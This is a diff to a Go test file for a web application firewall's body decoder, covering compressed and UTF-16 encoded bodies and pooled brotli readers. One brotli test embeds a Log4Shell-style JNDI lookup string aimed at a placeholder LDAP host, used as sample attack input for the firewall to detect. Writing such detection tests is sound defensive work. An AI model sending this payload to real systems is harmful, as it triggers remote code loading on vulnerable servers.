@@ -5,6 +5,7 @@ import (
 	"compress/flate"
 	"compress/gzip"
 	"compress/zlib"
+	"fmt"
 	"io"
 	"net/http"
 	"net/http/httptest"
@@ -87,6 +88,9 @@ func TestDecodeWAFBody(t *testing.T) {
 		{name: "gzip prefix decodes what it can", encoding: "gzip", raw: gzipBytes(t, wafDecodeJSON+strings.Repeat("b", 4000))[:40],
 			rawTruncated: true, want: "", wantTruncated: true},
 		{name: "corrupt gzip is scored as sent", encoding: "gzip", raw: []byte("not gzip"), want: "not gzip"},
+		// Raw deflate reads most text as a fixed-Huffman block that ends
+		// early: a complete body that does not inflate is scored as sent.
+		{name: "plain json declared deflate", encoding: "deflate", raw: []byte(wafDecodeJSON), want: wafDecodeJSON},
 		{name: "utf-8 BOM dropped", ctype: "application/json", raw: bomJSON, want: wafDecodeJSON},
 		{name: "utf-16 little-endian, no BOM", ctype: "application/json; charset=utf-16", raw: utf16LE, want: wafDecodeJSON},
 		{name: "utf-16 big-endian, no BOM", ctype: "application/json; charset=utf-16", raw: utf16BE, want: wafDecodeJSON},
@@ -101,7 +105,7 @@ func TestDecodeWAFBody(t *testing.T) {
 		{name: "gzip and utf-16", encoding: "gzip", ctype: "application/json; charset=utf-16", raw: gzipBytes(t, string(utf16LE)), want: wafDecodeJSON},
 	} {
 		t.Run(tc.name, func(t *testing.T) {
-			got, truncated := decodeWAFBody(tc.raw, tc.rawTruncated, tc.encoding, tc.ctype, limit)
+			got, truncated, _ := decodeWAFBody(tc.raw, tc.rawTruncated, tc.encoding, tc.ctype, limit)
 			if tc.name == "gzip prefix decodes what it can" {
 				if !strings.HasPrefix(wafDecodeJSON+strings.Repeat("b", 4000), string(got)) || !truncated {
 					t.Fatalf("got %q truncated=%v, want a prefix of the body, truncated", got, truncated)
@@ -152,10 +156,80 @@ func TestApplyWAFEmergencyDecodesBody(t *testing.T) {
 	if h.applyWAFEmergency(newDeadlineRecorder(), r, App{ID: "app-1", AccountID: "acct-1"}, &wafInlineBody{}) {
 		t.Fatal("clean check refused the request")
 	}
-	if string(checker.last.Body) != wafDecodeJSON {
-		t.Fatalf("checked body %q, want the decoded JSON", checker.last.Body)
+	if string(checker.last.Body) != wafDecodeJSON || !bytes.Equal(checker.last.SentBody, sent) {
+		t.Fatalf("checked body %q (as sent %d bytes), want the decoded JSON and the %d bytes sent", checker.last.Body, len(checker.last.SentBody), len(sent))
 	}
 	if got, err := io.ReadAll(r.Body); err != nil || !bytes.Equal(got, sent) {
 		t.Errorf("app received %d bytes (%v), want the %d bytes sent", len(got), err, len(sent))
+	}
+}
+
+func mustUTF16LEDecode(s string) []byte {
+	out, err := unicode.UTF16(unicode.LittleEndian, unicode.IgnoreBOM).NewDecoder().Bytes([]byte(s))
+	if err != nil {
+		panic(err)
+	}
+	return out
+}
+
+// Code review of amendment 9: decoding says when it changed the body, so
+// the caller scores the bytes as sent too; a BOM alone does not count.
+func TestDecodeWAFBodyChanged(t *testing.T) {
+	for _, tc := range []struct {
+		name, encoding, ctype string
+		raw                   []byte
+		want                  bool
+	}{
+		{"plain", "", "application/json", []byte(wafDecodeJSON), false},
+		{"bom only", "", "application/json", append([]byte{0xEF, 0xBB, 0xBF}, wafDecodeJSON...), false},
+		{"gzip", "gzip", "application/json", gzipBytes(t, wafDecodeJSON), true},
+		{"ascii declared utf-16le", "", "application/json; charset=utf-16le", []byte(wafDecodeJSON), true},
+		{"corrupt deflate", "deflate", "application/json", []byte(wafDecodeJSON), false},
+		{"latin-1", "", "text/plain; charset=iso-8859-1", []byte("caf\xe9"), false},
+	} {
+		if _, _, got := decodeWAFBody(tc.raw, false, tc.encoding, tc.ctype, 1024); got != tc.want {
+			t.Errorf("%s: changed = %v, want %v", tc.name, got, tc.want)
+		}
+	}
+}
+
+// Code review of amendment 9: one request's body is decoded once, at the
+// largest limit, and a smaller limit gets a prefix of it.
+func TestWAFInlineBodyDecodesOnce(t *testing.T) {
+	big := strings.Repeat("a", 3*api.EdgeWAFMaxInlineBodyBytes)
+	sent := gzipBytes(t, big)
+	r := httptest.NewRequest(http.MethodPost, "http://app.example.test/api", bytes.NewReader(sent))
+	r.Header.Set("Content-Encoding", "gzip")
+	w := newDeadlineRecorder()
+	var b wafInlineBody
+	full := b.inspect(w, r, App{ID: "app-1"}, api.EdgeWAFEmergencyMaxBodyBytes)
+	decoded := b.decoded
+	small := b.inspect(w, r, App{ID: "app-1"}, api.EdgeWAFMaxInlineBodyBytes)
+	if string(full.Body) != big || full.Truncated || !bytes.Equal(full.Sent, sent) {
+		t.Fatalf("full view = %d bytes (truncated %v, sent %d)", len(full.Body), full.Truncated, len(full.Sent))
+	}
+	if string(small.Body) != big[:api.EdgeWAFMaxInlineBodyBytes] || !small.Truncated || len(small.Sent) == 0 {
+		t.Fatalf("small view = %d bytes (truncated %v, sent %d)", len(small.Body), small.Truncated, len(small.Sent))
+	}
+	if &b.decoded[0] != &decoded[0] {
+		t.Error("the smaller limit decoded the body again")
+	}
+}
+
+// Code review of amendment 9: brotli readers are pooled, so a reader that
+// held a ring buffer decodes the next body correctly.
+func TestDecodeWAFBrotliPooled(t *testing.T) {
+	for i := range 3 {
+		body := fmt.Sprintf(`{"n":%d,"q":"${jndi:ldap://x/a}"}`, i)
+		got, err := decodeWAFBrotli(brotliBytes(body), 1024)
+		if err != nil || string(got) != body {
+			t.Fatalf("decode %d = %q, %v", i, got, err)
+		}
+	}
+	if _, err := decodeWAFBrotli([]byte("not brotli at all"), 1024); err == nil {
+		t.Error("garbage decoded as brotli")
+	}
+	if got, err := decodeWAFBrotli(brotliBytes("ok"), 1024); err != nil || string(got) != "ok" {
+		t.Fatalf("decode after an error = %q, %v", got, err)
 	}
 }
